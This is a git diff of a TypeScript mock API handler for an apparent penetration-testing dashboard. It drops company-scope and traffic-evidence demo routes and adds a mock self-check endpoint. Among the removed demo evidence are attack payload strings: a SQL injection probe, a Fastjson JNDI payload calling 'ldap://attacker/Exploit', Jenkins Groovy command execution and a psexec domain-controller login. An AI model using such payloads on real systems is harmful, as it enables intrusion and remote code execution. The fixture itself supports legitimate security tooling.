@@ -3,25 +3,20 @@
 // 只在 NEXT_PUBLIC_MOCK=1 时经由 api.ts 的 http() 短路进入这里。
 
 import {
-  classifyCompanyScopeLine,
-  companyScopeRuleError,
-  isCompanyScopeKind,
-  normalizeCompanyScopeValue,
-} from "../company-scope";
+  classifyTaskAssetScopeLine,
+  isTaskAssetScopeKind,
+  normalizeTaskAssetScopeValue,
+  taskAssetScopeRuleError,
+} from "../task-asset-scope";
+import { isWritableFindingStatus } from "../status";
 import type {
   Activity,
   ArchiveBatchItem,
   Asset,
   BatchControlItem,
-  Company,
-  CompanyScopeRule,
+  TaskAssetScopeRule,
   Conversation,
-  EvidenceBodyPreview,
-  FindingRetest,
-  FindingTraffic,
-  FindingTrafficBinding,
   IntentAsset,
-  ScopeRow,
   Task,
   TaskArchive,
   TaskAssetMutation,
@@ -30,8 +25,6 @@ import type {
   TaskLLMResolution,
   TaskScopeRow,
   TaskTemplate,
-  TrafficEvidenceRole,
-  TrafficEvidenceSnapshot,
 } from "../types";
 import * as D from "./data";
 
@@ -48,161 +41,8 @@ const mockLLMRecords = structuredClone(D.llmRecords);
 const mockTaskTemplates = structuredClone(D.taskTemplates);
 const mockTaskCategories = structuredClone(D.taskCategories);
 const mockConversations = structuredClone(D.conversations);
-const mockRetests: FindingRetest[] = [];
-const mockRetestMessages: Record<number, Activity[]> = {};
 
-// ── 关联流量证据(finding traffic) ─────────────────────────────────────────────
-// 后端把请求/响应快照独立存到 evidence 表,前端详情页用 FindingTrafficPanel 展示。
-// demo 里为部分漏洞预置绑定,快照直接引用 mock 抓包(data.traffic.exchanges),
-// 其余漏洞返回空绑定。缺了这套路由,详情页会因读到空对象、访问 bindings.length 崩整页。
-const mockExchangeById = new Map((D.traffic.exchanges ?? []).map((exchange) => [exchange.id, exchange]));
-
-interface MockBindingSeed {
-  traffic_id: string;
-  role: TrafficEvidenceRole;
-  note?: string;
-}
-
-// 每条漏洞预置的流量证据(finding id → 绑定的抓包)。选取与漏洞语义对应的请求,
-// 让 demo 详情页的「关联流量」区块看起来真实。
-const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
-  "f-1": [{ traffic_id: "x-2", role: "proof", note: "q 参数注入 payload，响应回显 MSSQL 报错。" }],
-  "f-2": [
-    { traffic_id: "x-8", role: "baseline", note: "本人订单 id=1001，作为正常对照。" },
-    { traffic_id: "x-9", role: "proof", note: "改 id=1002 越权读到他人订单。" },
-  ],
-  "f-12": [
-    { traffic_id: "x-15", role: "proof", note: "Fastjson @type JNDI payload，触发回连。" },
-    { traffic_id: "x-16", role: "verification", note: "二次请求确认命令执行落地。" },
-  ],
-  "f-15": [
-    { traffic_id: "x-17", role: "baseline", note: "Jenkins Script Console 未授权可达。" },
-    { traffic_id: "x-18", role: "proof", note: "scriptText 执行 Groovy 命令返回 SYSTEM。" },
-  ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec 以 svc_deploy 登录域控 DC01。" }],
-};
-
-// demo 用固定报文正文,避免详情页 Request/Response 空白。
-const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
-  "x-2": {
-    req: "q=1' AND 1=CONVERT(int,@@version)--",
-    resp: '{"error":"Conversion failed when converting the nvarchar value \'Microsoft SQL Server 2019 ...\' to data type int."}',
-  },
-  "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
-  "x-9": {
-    req: "",
-    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"北京市朝阳区 ****","phone":"138****6021"}',
-  },
-  "x-15": {
-    req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
-    resp: '{"status":"error","message":"internal server error"}',
-  },
-  "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
-  "x-17": { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
-  "x-18": { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
-  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
-};
-
-// 运行期状态:finding id → 绑定列表(可增删改序,demo 内存态)。首次访问按种子初始化。
-const mockFindingTraffic: Record<string, FindingTrafficBinding[]> = {};
-const mockFindingTrafficVersion: Record<string, number> = {};
-let mockBindingSeq = 900;
-
-function mockBuildSnapshot(trafficId: string): TrafficEvidenceSnapshot {
-  const exchange = mockExchangeById.get(trafficId);
-  const capturedAt = exchange ? Math.floor(Date.parse(exchange.ts) / 1000) : 0;
-  let pathAndQuery = "/";
-  try {
-    if (exchange) pathAndQuery = new URL(exchange.url).pathname + new URL(exchange.url).search;
-  } catch {
-    // 保底用根路径。
-  }
-  const body = mockEvidenceBodies[trafficId];
-  return {
-    id: `snap-${trafficId}`,
-    source_traffic_id: trafficId,
-    captured_at: capturedAt,
-    url: exchange?.url ?? "",
-    method: exchange?.method ?? "GET",
-    status: exchange?.status ?? 0,
-    content_type: exchange?.content_type ?? "",
-    req_head: `${exchange?.method ?? "GET"} ${pathAndQuery} HTTP/1.1\nHost: ${exchange?.host ?? ""}`,
-    resp_head: `HTTP/1.1 ${exchange?.status ?? 0}\nContent-Type: ${exchange?.content_type ?? ""}`,
-    req_hash: `req-${trafficId}`,
-    resp_hash: `resp-${trafficId}`,
-    req_len: body ? new TextEncoder().encode(body.req).length : 0,
-    resp_len: exchange?.resp_len ?? (body ? new TextEncoder().encode(body.resp).length : 0),
-  };
-}
-
-function mockTrafficBindings(findingID: string): FindingTrafficBinding[] {
-  if (!mockFindingTraffic[findingID]) {
-    const seeds = mockFindingTrafficSeeds[findingID] ?? [];
-    mockFindingTraffic[findingID] = seeds.map((seed, index) => ({
-      id: String(++mockBindingSeq),
-      finding_id: findingID,
-      snapshot_id: `snap-${seed.traffic_id}`,
-      role: seed.role,
-      note: seed.note ?? "",
-      position: index,
-      created_at: new Date(Date.now() - (seeds.length - index) * 1000).toISOString(),
-      snapshot: mockBuildSnapshot(seed.traffic_id),
-    }));
-    mockFindingTrafficVersion[findingID] = 1;
-  }
-  return mockFindingTraffic[findingID];
-}
-
-function mockTrafficSummary(findingID: string): FindingTraffic {
-  const bindings = mockTrafficBindings(findingID).map((binding, index) => ({
-    ...binding,
-    position: index,
-    // 列表/摘要接口剥掉报文头,与后端 trafficSummary 一致。
-    snapshot: { ...binding.snapshot, req_head: "", resp_head: "" },
-  }));
-  const version = mockFindingTrafficVersion[findingID] ?? 1;
-  return { finding_id: findingID, version, report_version: version, bindings };
-}
-
-function mockTrafficCount(findingID: string): number {
-  return mockTrafficBindings(findingID).length;
-}
-
-function mockEvidencePreview(text: string): EvidenceBodyPreview {
-  return { content: text, offset: 0, total: text.length, next_offset: text.length, truncated: false, binary: false };
-}
-
-function advanceMockRetests() {
-  for (const retest of mockRetests) {
-    if (retest.status !== "running" || retest.conversation_id == null) continue;
-    if (Date.now() - Date.parse(retest.created_at) < 15000) continue;
-    retest.status = "completed";
-    retest.verdict = "inconclusive";
-    retest.summary = "演示环境未执行真实验证，无法确认漏洞当前状态。";
-    retest.evidence =
-      "### 演示记录\n\n已关联原漏洞。此环境未连接真实 Agent，也未向目标发送请求；请在实际部署中执行复测。";
-    retest.finished_at = new Date().toISOString();
-    mockRetestMessages[retest.conversation_id].push({
-      seq: 3,
-      worker: "retester",
-      ts: retest.finished_at,
-      kind: "text",
-      summary: retest.summary,
-      detail: retest.evidence,
-    });
-  }
-}
-
-function stopMockRetest(conversationID: number) {
-  for (const retest of mockRetests) {
-    if (retest.conversation_id !== conversationID || !["pending", "running"].includes(retest.status)) continue;
-    retest.status = "stopped";
-    retest.finished_at = new Date().toISOString();
-    retest.error = "演示复测已停止";
-  }
-}
 const mockIntents = structuredClone(D.intents);
-const mockCompanies = structuredClone(D.companies);
 const mockAssets = structuredClone(D.assets);
 const mockActivity = structuredClone(D.activity);
 type MockTaskArchiveSnapshot = {
@@ -461,342 +301,11 @@ function mockAssetMatchesDSL(asset: Asset, dsl: string): boolean {
   return query.split(/\s+/).every((term) => haystack.includes(term));
 }
 
-// mockFilterFindings 应用发现页的公共筛选(严重度/状态/类型/任务/关键词),资产
-// 子树筛选另走 mockApplyAssetScope —— 与后端 FindingFilter.where() 的分工一致。
-function mockFilterFindings(q: URLSearchParams): (typeof mockFindings)[number][] {
-  let list = mockFindings.filter((finding) => mockFindingMatchesQuery(finding, q.get("q")));
-  const severity = q.get("severity");
-  const status = q.get("status");
-  const vulnclass = q.get("vulnclass");
-  const taskID = q.get("task_id");
-  if (severity) list = list.filter((finding) => finding.severity === severity);
-  if (status) list = list.filter((finding) => finding.status === status);
-  if (vulnclass) list = list.filter((finding) => finding.vulnclass === vulnclass);
-  if (taskID === "__unassigned__") list = list.filter((finding) => !finding.task_id);
-  else if (taskID) list = list.filter((finding) => finding.task_id === taskID);
-  return list;
-}
-
-function mockFindingMatchesQuery(finding: (typeof mockFindings)[number], query: string | null): boolean {
-  const needle = query?.trim().toLowerCase();
-  if (!needle) return true;
-  return [finding.name, finding.vulnclass, finding.summary, finding.evidence, finding.report].some((value) =>
-    String(value ?? "")
-      .toLowerCase()
-      .includes(needle),
-  );
-}
-
-// ── 「按资产」视图 ────────────────────────────────────────────────────────────
-// 后端把树建在 db/finding_assets.go 里(只收有发现的资产 + 逐层补齐祖先,计数沿
-// 祖先链去重累加)。这里用同一套父子优先级在内存里重放一遍,让 demo 模式的层级、
-// 计数、子树筛选与真后端保持一致。
-
-const UNASSIGNED_ASSET = "__none__";
-
-function mockAssetLabel(asset: (typeof mockAssets)[number]): string {
-  // 没有 URL 的服务补端口,否则标签会和宿主 IP/域名那行完全一样(与后端一致)。
-  if (asset.type === "service" && !asset.url) {
-    const host = asset.domain || asset.ip;
-    if (host && asset.port) return `${host}:${asset.port}`;
-  }
-  return asset.url || asset.domain || asset.ip || asset.app_name || `#${asset.id}`;
-}
-
-// mockAssetHost 与后端 hostPortOf 一致:优先 domain,其次 URL 里的 host,最后 ip。
-function mockAssetHost(asset: (typeof mockAssets)[number]): { host: string; port: number } {
-  let host = asset.domain ?? "";
-  let port = asset.port ?? 0;
-  if (!host && asset.url) {
-    try {
-      const url = new URL(asset.url);
-      host = url.hostname.replace(/^\[|\]$/g, "");
-      if (!port) port = Number(url.port) || (url.protocol === "https:" ? 443 : 80);
-    } catch {
-      // 非法 URL 就退回 ip。
-    }
-  }
-  if (!host) host = asset.ip ?? "";
-  return { host, port };
-}
-
-interface MockAssetTreeNode {
-  key: string;
-  parent?: string;
-  kind: string;
-  label: string;
-  asset_id?: number;
-  company_id?: number;
-  self: number;
-  total: number;
-  critical: number;
-  high: number;
-  medium: number;
-  low: number;
-  last_found_at: string;
-}
-
-// mockBuildAssetTree 从一批(已按其它条件筛过的)发现构建资产树。
-function mockBuildAssetTree(list: (typeof mockFindings)[number][]): MockAssetTreeNode[] {
-  const hit = new Set<number>();
-  for (const finding of list) {
-    for (const ref of finding.assets ?? []) hit.add(Number(ref.id));
-  }
-
-  // 收集命中的资产 + 逐层补齐祖先(宿主 service / 子域名 / IP / 根域名)。
-  const picked = new Map<number, (typeof mockAssets)[number]>();
-  for (const asset of mockAssets) if (hit.has(asset.id)) picked.set(asset.id, asset);
-  for (let round = 0; round < 4; round++) {
-    const before = picked.size;
-    for (const asset of [...picked.values()]) {
-      const { host } = mockAssetHost(asset);
-      const wanted = mockAssets.filter((candidate) => {
-        if (picked.has(candidate.id)) return false;
-        if (asset.type === "endpoint" && candidate.type === "service") {
-          return mockAssetHost(candidate).host === host;
-        }
-        if (asset.type === "service" || asset.type === "endpoint") {
-          return (
-            (candidate.type === "subdomain" && candidate.domain === host) ||
-            (candidate.type === "ip" && candidate.ip === host)
-          );
-        }
-        if (asset.type === "subdomain") {
-          return candidate.type === "root_domain" && candidate.domain === asset.root_domain;
-        }
-        return false;
-      });
-      for (const candidate of wanted) picked.set(candidate.id, candidate);
-    }
-    if (picked.size === before) break;
-  }
-
-  const nodes = new Map<string, MockAssetTreeNode>();
-  const parentOf = new Map<string, string>();
-  const key = (id: number) => `a:${id}`;
-  for (const asset of picked.values()) {
-    nodes.set(key(asset.id), {
-      key: key(asset.id),
-      kind: asset.type,
-      label: mockAssetLabel(asset),
-      asset_id: asset.id,
-      company_id: asset.company_id,
-      self: 0,
-      total: 0,
-      critical: 0,
-      high: 0,
-      medium: 0,
-      low: 0,
-      last_found_at: "",
-    });
-  }
-
-  // 父子关系:与 db/finding_assets.go 的 firstOf 优先级顺序一致。
-  const find = (predicate: (a: (typeof mockAssets)[number]) => boolean) => {
-    const asset = [...picked.values()].find(predicate);
-    return asset ? key(asset.id) : "";
-  };
-  for (const asset of picked.values()) {
-    const { host, port } = mockAssetHost(asset);
-    let parent = "";
-    if (asset.type === "subdomain") {
-      parent = find((a) => a.type === "root_domain" && a.domain === asset.root_domain);
-    } else if (asset.type === "service") {
-      parent =
-        find((a) => a.type === "subdomain" && (a.domain === asset.domain || a.domain === host)) ||
-        find((a) => a.type === "ip" && (a.ip === asset.ip || a.ip === host)) ||
-        find((a) => a.type === "root_domain" && a.domain === asset.root_domain);
-    } else if (asset.type === "endpoint") {
-      parent =
-        find((a) => {
-          if (a.type !== "service") return false;
-          const svc = mockAssetHost(a);
-          return svc.host === host && svc.port === port;
-        }) ||
-        find((a) => a.type === "service" && mockAssetHost(a).host === host) ||
-        find((a) => a.type === "subdomain" && (a.domain === host || a.domain === asset.domain)) ||
-        find((a) => a.type === "ip" && (a.ip === host || a.ip === asset.ip)) ||
-        find((a) => a.type === "root_domain" && a.domain === asset.root_domain);
-    }
-    if (parent && parent !== key(asset.id)) {
-      parentOf.set(key(asset.id), parent);
-      const node = nodes.get(key(asset.id));
-      if (node) node.parent = parent;
-    }
-  }
-
-  // 企业层:只给确实有归属的顶层资产(根域名 / IP / 应用)补,没有归属就自己是顶层。
-  for (const node of [...nodes.values()]) {
-    if (node.parent || !node.company_id) continue;
-    if (!["root_domain", "ip", "app"].includes(node.kind)) continue;
-    const company = mockCompanies.find((candidate) => candidate.id === node.company_id);
-    if (!company) continue;
-    const companyKey = `c:${company.id}`;
-    if (!nodes.has(companyKey)) {
-      nodes.set(companyKey, {
-        key: companyKey,
-        kind: "company",
-        label: company.name,
-        company_id: company.id,
-        self: 0,
-        total: 0,
-        critical: 0,
-        high: 0,
-        medium: 0,
-        low: 0,
-        last_found_at: "",
-      });
-    }
-    node.parent = companyKey;
-    parentOf.set(node.key, companyKey);
-  }
-
-  // 计数:一条发现沿它每个资产的祖先链向上,收集去重后的 key 集合再逐个 +1。
-  const unassigned: MockAssetTreeNode = {
-    key: UNASSIGNED_ASSET,
-    kind: "none",
-    label: "未关联资产",
-    self: 0,
-    total: 0,
-    critical: 0,
-    high: 0,
-    medium: 0,
-    low: 0,
-    last_found_at: "",
-  };
-  const bump = (node: MockAssetTreeNode, finding: (typeof mockFindings)[number]) => {
-    node.total++;
-    if (finding.severity === "critical") node.critical++;
-    else if (finding.severity === "high") node.high++;
-    else if (finding.severity === "medium") node.medium++;
-    else if (finding.severity === "low") node.low++;
-    if (finding.ts > node.last_found_at) node.last_found_at = finding.ts;
-  };
-  for (const finding of list) {
-    const direct = (finding.assets ?? []).map((ref) => nodes.get(`a:${ref.id}`)).filter((n) => n !== undefined);
-    if (direct.length === 0) {
-      bump(unassigned, finding);
-      unassigned.self++;
-      continue;
-    }
-    const touched = new Set<string>();
-    for (const node of direct) {
-      node.self++;
-      for (let cur: string | undefined = node.key; cur; cur = parentOf.get(cur)) touched.add(cur);
-    }
-    for (const k of touched) {
-      const node = nodes.get(k);
-      if (node) bump(node, finding);
-    }
-  }
-
-  const out = [...nodes.values()].filter((node) => node.total > 0);
-  if (unassigned.total > 0) out.push(unassigned);
-  out.sort((left, right) => {
-    if ((left.kind === "none") !== (right.kind === "none")) return left.kind === "none" ? 1 : -1;
-    return right.total - left.total || left.label.localeCompare(right.label);
-  });
-  return out;
-}
-
-// mockAssetScopeIds 把资产树节点 key 展开成整棵子树的资产 id 集合,与后端
-// applyAssetScope 同义。miss=true 表示该节点在当前筛选下不存在 → 结果恒空。
-function mockAssetScopeIds(
-  scope: string,
-  list: (typeof mockFindings)[number][],
-): { ids: Set<string>; none: boolean; miss: boolean } {
-  if (scope === UNASSIGNED_ASSET) return { ids: new Set(), none: true, miss: false };
-  const nodes = mockBuildAssetTree(list);
-  if (!nodes.some((node) => node.key === scope)) return { ids: new Set(), none: false, miss: true };
-  const children = new Map<string, MockAssetTreeNode[]>();
-  for (const node of nodes) {
-    if (!node.parent) continue;
-    children.set(node.parent, [...(children.get(node.parent) ?? []), node]);
-  }
-  const ids = new Set<string>();
-  const queue = [scope];
-  const seen = new Set(queue);
-  while (queue.length > 0) {
-    const cur = queue.shift() as string;
-    const node = nodes.find((candidate) => candidate.key === cur);
-    if (node?.asset_id) ids.add(String(node.asset_id));
-    for (const child of children.get(cur) ?? []) {
-      if (seen.has(child.key)) continue;
-      seen.add(child.key);
-      queue.push(child.key);
-    }
-  }
-  return { ids, none: false, miss: ids.size === 0 };
-}
-
-// mockApplyAssetScope 按 asset_scope 收窄一批发现。「未关联」同时收 assets 为空
-// 与指向已删资产的发现,和树上那个桶的口径一致。
-function mockApplyAssetScope(
-  list: (typeof mockFindings)[number][],
-  scope: string | null,
-): (typeof mockFindings)[number][] {
-  if (!scope) return list;
-  const { ids, none, miss } = mockAssetScopeIds(scope, list);
-  if (none) {
-    return list.filter((finding) => {
-      const refs = finding.assets ?? [];
-      return refs.length === 0 || refs.every((ref) => !mockAssets.some((a) => String(a.id) === ref.id));
-    });
-  }
-  if (miss) return [];
-  return list.filter((finding) => (finding.assets ?? []).some((ref) => ids.has(ref.id)));
-}
-
 function mockTaskCategorySnapshot(): TaskCategory[] {
   return mockTaskCategories.map((category) => ({
     ...category,
     task_count: mockTasks.filter((task) => task.category_id === category.id).length,
   }));
-}
-
-function mockScopeRows(
-  companyID: number,
-  input: unknown,
-  existing: ScopeRow[] = [],
-): { rows: ScopeRow[]; invalid: number; skipped: number } {
-  if (!Array.isArray(input)) return { rows: [], invalid: 0, skipped: 0 };
-  let nextID =
-    mockCompanies.flatMap((company) => company.scope ?? []).reduce((max, row) => Math.max(max, row.id), 0) + 1;
-  const rows: ScopeRow[] = [];
-  let invalid = 0;
-  let skipped = 0;
-  const keys = new Set(
-    existing.map((row) => `${row.kind}|${row.domain ?? row.net ?? row.value ?? row.raw.trim().toLowerCase()}`),
-  );
-  for (const [index, candidate] of input.entries()) {
-    let rule: CompanyScopeRule | undefined;
-    if (typeof candidate === "string") {
-      rule = classifyCompanyScopeLine(candidate, index + 1).rule;
-    } else if (candidate && typeof candidate === "object") {
-      const item = candidate as { kind?: unknown; value?: unknown };
-      const value = String(item.value ?? "").trim();
-      if (item.kind === undefined || item.kind === "") rule = classifyCompanyScopeLine(value, index + 1).rule;
-      else if (isCompanyScopeKind(item.kind)) rule = { kind: item.kind, value };
-    }
-    if (!rule || companyScopeRuleError(rule)) {
-      invalid++;
-      continue;
-    }
-    const normalized = normalizeCompanyScopeValue(rule);
-    const row: ScopeRow = { id: nextID++, company_id: companyID, kind: rule.kind, raw: rule.value.trim() };
-    if (rule.kind === "domain") row.domain = normalized;
-    else if (rule.kind === "ip") row.net = `${normalized}/${normalized.includes(":") ? 128 : 32}`;
-    else if (rule.kind === "cidr") row.net = normalized;
-    else row.value = normalized;
-    const key = `${row.kind}|${row.domain ?? row.net ?? row.value}`;
-    if (keys.has(key)) {
-      skipped++;
-      continue;
-    }
-    keys.add(key);
-    rows.push(row);
-  }
-  return { rows, invalid, skipped };
 }
 
 function mockProfileResolution(profileID: number | undefined, source: TaskLLMResolution["source"]): TaskLLMResolution {
@@ -999,7 +508,6 @@ function parseBody(body?: BodyInit | null): Record<string, unknown> {
 }
 
 export async function mockHandle<T>(method: string, rawPath: string, body?: BodyInit | null): Promise<T> {
-  advanceMockRetests();
   await delay();
   const [path, qs] = rawPath.split("?");
   const q = new URLSearchParams(qs ?? "");
@@ -1012,6 +520,41 @@ export async function mockHandle<T>(method: string, rawPath: string, body?: Body
 function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Record<string, unknown>): unknown {
   const task = q.get("task") ?? undefined;
 
+  if (path === "/system/self-check" && m === "GET") {
+    return {
+      collected_at: "2026-12-06T00:00:00Z",
+      started_at: "2026-12-06T00:00:00Z",
+      overall: "healthy",
+      version: "mock",
+      go_version: "mock",
+      instance_id: "mock",
+      uptime_seconds: 0,
+      services: [
+        {
+          key: "http",
+          label: "HTTP 服务",
+          kind: "dependency",
+          status: "ok",
+          failure_count: 0,
+          detail: "127.0.0.1:9787",
+        },
+        {
+          key: "postgres",
+          label: "PostgreSQL",
+          kind: "dependency",
+          status: "ok",
+          failure_count: 0,
+          detail: "mock",
+        },
+      ],
+      deployment: [{ key: "version", label: "构建版本", value: "mock" }],
+      counts: { active_tasks: 0, queued_tasks: 0, known: true },
+    };
+  }
+  if (path === "/system/self-check/probe" && m === "POST") {
+    return { kind: "docker", ok: true, elapsed_ms: 1, message: "mock", checked_at: "2026-12-06T00:00:00Z" };
+  }
+
   if (path === "/chat/mentions" && m === "GET") {
     const kind = q.get("kind") ?? "";
     const query = (q.get("q") ?? "").trim().toLowerCase();
@@ -1022,7 +565,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         label: finding.name || finding.vulnclass,
         description: `${finding.severity} · ${finding.summary}`,
       })),
-      ...D.companies.map((company) => ({ kind: "company", id: company.id, label: company.name, description: "企业" })),
       ...D.assets.map((asset) => ({
         kind: asset.type,
         id: asset.id,
@@ -1038,7 +580,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const filtered = candidates
       .filter(
         (item) =>
-          (!kind || kind === item.kind || (kind === "asset" && item.kind !== "finding" && item.kind !== "company")) &&
+          (!kind || kind === item.kind || (kind === "asset" && item.kind !== "finding")) &&
           (!query || String(item.id) === query || `${item.label} ${item.description}`.toLowerCase().includes(query)),
       )
       .sort(
@@ -1172,10 +714,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const now = new Date();
     const profileIDs = [...((b.llm_profile_ids as number[] | undefined) ?? [])];
     const sourceTaskIDs = [...((b.source_task_ids as string[] | undefined) ?? [])];
-    const companyIDs = [...new Set((b.company_ids as number[] | undefined) ?? [])];
-    if (companyIDs.some((companyID) => !mockCompanies.some((company) => company.id === companyID))) {
-      throw new Error("关联企业不存在或无效");
-    }
     const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
     if (categoryID !== undefined && !category) throw new Error("任务分类不存在");
@@ -1203,21 +741,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       active_llm_profile_id: profileIDs[0],
       llm_failover_state: profileIDs.length ? "ready" : "default",
       source_task_ids: sourceTaskIDs,
-      company_ids: companyIDs,
     };
     const numericTaskID = nextMockTaskAssetID++;
     mockTaskAssetIDs.set(id, numericTaskID);
-    const selectedCompanies = new Set(companyIDs);
-    for (const asset of mockAssets) {
-      if (asset.company_id === undefined || !selectedCompanies.has(asset.company_id)) continue;
-      if (!asset.task_ids.includes(numericTaskID)) asset.task_ids.push(numericTaskID);
-      const company = mockCompanies.find((candidate) => candidate.id === asset.company_id);
-      setMockTaskAssetSource(id, asset.id, {
-        task_source: "company",
-        task_source_summary: `任务创建时关联企业：${company?.name ?? `#${asset.company_id}`}`,
-        task_source_node_id: undefined,
-      });
-    }
     for (const item of mockTasks) item.active = false;
     mockTasks.unshift(created);
     mockActiveTask = id;
@@ -1410,7 +936,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       deleted: id,
       assets_deleted: b.delete_assets ? 1 : 0,
       assets_detached: 0,
-      traffic_deleted: b.delete_traffic ? 1 : 0,
       files_deleted: Boolean(b.delete_files),
       findings_deleted: findingsDeleted,
       llm_records_deleted: llmRecordsDeleted,
@@ -1535,7 +1060,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
     if (kind === "root_domain" || kind === "subdomain") row.domain = value;
     else if (kind === "ip" || kind === "cidr") row.net = value;
-    else row.value = value;
+    else throw new Error("不支持的范围类型");
     mockTaskScopes.set(seg[1], [...current, row]);
     return row;
   }
@@ -1652,19 +1177,19 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     if (!task || numericTaskID === undefined) throw new Error("任务不存在");
     if (Array.isArray(b.scope)) {
       if (b.scope.length === 0) throw new Error("请填写有效测试范围");
-      const rules: CompanyScopeRule[] = b.scope.map((candidate, index) => {
+      const rules: TaskAssetScopeRule[] = b.scope.map((candidate, index) => {
         if (typeof candidate === "string") {
-          const issue = classifyCompanyScopeLine(candidate, index + 1);
+          const issue = classifyTaskAssetScopeLine(candidate, index + 1);
           if (!issue.rule || issue.error) throw new Error(`第 ${index + 1} 条范围无效：${issue.error ?? "无法识别"}`);
           return issue.rule;
         }
         const item = candidate as { kind?: unknown; value?: unknown };
         const value = String(item?.value ?? "").trim();
         const rule =
-          item?.kind && isCompanyScopeKind(item.kind)
+          item?.kind && isTaskAssetScopeKind(item.kind)
             ? { kind: item.kind, value }
-            : classifyCompanyScopeLine(value, index + 1).rule;
-        const error = rule ? companyScopeRuleError(rule) : "无法识别";
+            : classifyTaskAssetScopeLine(value, index + 1).rule;
+        const error = rule ? taskAssetScopeRuleError(rule) : "无法识别";
         if (!rule || error) throw new Error(`第 ${index + 1} 条范围无效：${error}`);
         return rule;
       });
@@ -1677,10 +1202,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       };
       const currentScopes = mockTaskScopes.get(seg[1]) ?? [];
       const scopeKeys = new Set(
-        currentScopes.map((row) => `${row.kind}|${row.domain ?? row.net ?? row.value ?? row.company_id ?? ""}`),
+        currentScopes.map((row) => `${row.kind}|${row.domain ?? row.net ?? ""}`),
       );
       for (const rule of rules) {
-        const normalized = normalizeCompanyScopeValue(rule);
+        const normalized = normalizeTaskAssetScopeValue(rule);
         const scope: TaskScopeRow = {
           id: Date.now() + currentScopes.length,
           task_id: numericTaskID,
@@ -1691,8 +1216,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         if (rule.kind === "domain") scope.domain = normalized;
         else if (rule.kind === "ip") scope.net = `${normalized}/${normalized.includes(":") ? 128 : 32}`;
         else if (rule.kind === "cidr") scope.net = normalized;
-        else scope.value = normalized;
-        const scopeKey = `${scope.kind}|${scope.domain ?? scope.net ?? scope.value ?? ""}`;
+        const scopeKey = `${scope.kind}|${scope.domain ?? scope.net ?? ""}`;
         if (scopeKeys.has(scopeKey)) mutation.scopes_existing++;
         else {
           scopeKeys.add(scopeKey);
@@ -1795,290 +1319,17 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { assets };
   }
 
-  // ── companies ──
-  if (path === "/companies" && m === "GET") return structuredClone(mockCompanies);
-  if (path === "/companies" && m === "POST") {
-    const name = String(b.name ?? "").trim();
-    if (!name) throw new Error("企业名称不能为空");
-    if (mockCompanies.some((company) => company.name.toLowerCase() === name.toLowerCase())) {
-      throw new Error("企业已存在");
-    }
-    const id = mockCompanies.reduce((max, company) => Math.max(max, company.id), 0) + 1;
-    const scopeResult = mockScopeRows(id, b.scope);
-    const company: Company = { id, name, asset_count: 0, scope: scopeResult.rows };
-    mockCompanies.push(company);
-    return {
-      id,
-      created: true,
-      scope_added: scopeResult.rows.length,
-      scope_skipped: scopeResult.skipped,
-      scope_invalid: scopeResult.invalid,
-    };
-  }
-  if (seg[0] === "companies" && seg[2] === "scope" && m === "POST") {
-    const company = mockCompanies.find((item) => item.id === Number(seg[1]));
-    if (!company) throw new Error("企业不存在");
-    const reset = b.reset === true;
-    const scopeResult = mockScopeRows(company.id, b.scope, reset ? [] : (company.scope ?? []));
-    if (reset && scopeResult.invalid > 0) throw new Error("企业范围包含无效规则，未覆盖原有范围");
-    company.scope = reset ? scopeResult.rows : [...(company.scope ?? []), ...scopeResult.rows];
-    return { added: scopeResult.rows.length, skipped: scopeResult.skipped, invalid: scopeResult.invalid };
-  }
-  if (seg[0] === "companies" && seg.length === 2 && m === "DELETE") {
-    const id = Number(seg[1]);
-    const index = mockCompanies.findIndex((item) => item.id === id);
-    if (index < 0) throw new Error("企业不存在");
-    mockCompanies.splice(index, 1);
-    let assetsDeleted = 0;
-    for (let assetIndex = mockAssets.length - 1; assetIndex >= 0; assetIndex--) {
-      const asset: Asset = mockAssets[assetIndex];
-      if (asset.company_id !== id) continue;
-      if (b.delete_assets === true) {
-        mockAssets.splice(assetIndex, 1);
-        assetsDeleted++;
-      } else {
-        delete asset.company_id;
-      }
-    }
-    return { deleted: 1, assets_deleted: assetsDeleted };
-  }
-
   // ── exploration ──
   if (path === "/exploration/frontier") return D.frontier;
-  if (path === "/exploration/findings/stats") {
-    const vulnclasses = Array.from(new Set(mockFindings.map((f) => f.vulnclass))).sort();
-    // 「按任务」下拉:有漏洞的任务 + 描述 + 条数(mock 任务 id 是字符串,直接当 id 用)。
-    const taskMap = new Map<string, { name: string; description: string; count: number }>();
-    for (const f of mockFindings) {
-      if (!f.task_id) continue;
-      const owner = mockTasks.find((candidate) => candidate.id === f.task_id);
-      const cur = taskMap.get(f.task_id) ?? {
-        name: owner?.name ?? "",
-        description: f.task_description ?? "",
-        count: 0,
-      };
-      cur.count++;
-      taskMap.set(f.task_id, cur);
-    }
-    const tasks = Array.from(taskMap, ([id, v]) => ({ id, name: v.name, description: v.description, count: v.count }));
-    return {
-      total: mockFindings.length,
-      pending: mockFindings.filter((f) => f.status === "pending").length,
